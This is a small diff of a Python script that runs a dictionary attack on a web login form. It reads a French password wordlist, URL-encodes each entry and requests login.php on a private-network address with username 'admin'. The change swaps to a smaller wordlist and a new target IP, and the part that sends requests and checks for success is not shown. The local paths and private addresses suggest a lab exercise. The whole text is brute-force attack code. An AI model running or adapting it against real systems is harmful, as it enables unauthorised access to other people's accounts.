@@ -1,6 +1,6 @@
 import requests
 from urllib.parse import quote
-file = open('C:/Users/TomYum/Desktop/wordlist/richelieu/french_passwords_top20000.txt')
+file = open('C:/Users/TomYum/Desktop/wordlist/richelieu/french_passwords_top5000.txt')
 passwords = file.readlines();
 file.close();
 total = len(passwords)
@@ -10,7 +10,7 @@ for password in passwords:
     count += 1;
     password = password.strip()
     encoded_password = quote(password)
-    url = f"http://192.168.1.10/login.php?username=admin&password={encoded_password}&submit=Login"
+    url = f"http://192.168.1.11/login.php?username=admin&password={encoded_password}&submit=Login"
     
     percent = (count/total) * 100
     print(f"\r[*] {count}/{total},{percent:.1f}%",end="",flush=True)
